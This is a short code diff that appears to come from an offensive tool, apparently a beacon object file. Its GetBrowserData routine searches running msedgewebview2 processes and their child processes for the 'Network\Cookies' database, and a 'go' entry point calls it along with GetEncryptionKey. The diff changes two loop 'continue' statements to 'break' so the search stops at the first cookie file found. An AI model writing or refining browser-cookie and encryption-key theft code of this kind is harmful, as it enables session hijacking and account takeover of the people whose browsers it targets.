@@ -258,7 +258,7 @@ VOID GetBrowserData() {
                     firstWebviewProcess = pe32.th32ProcessID;
                     if (GetBrowserFile(pe32.th32ProcessID, "Network\\Cookies")){
                         databaseStatus = TRUE;
-                        continue;
+                        break;
                     }
                 }else{
                     webviewProcessesIds[countWebviewProcess] = pe32.th32ProcessID;
@@ -274,7 +274,7 @@ VOID GetBrowserData() {
                 if(peParentId == firstWebviewProcess){ // check the process is child of the main msedgewebview2
                     if (GetBrowserFile(peId, "Network\\Cookies")){
                         databaseStatus = TRUE;
-                        continue;
+                        break;
                     }
                 }
             }
@@ -508,3 +508,4 @@ VOID go(char *buf, int len) {
     GetEncryptionKey();
     GetBrowserData();
 }
+
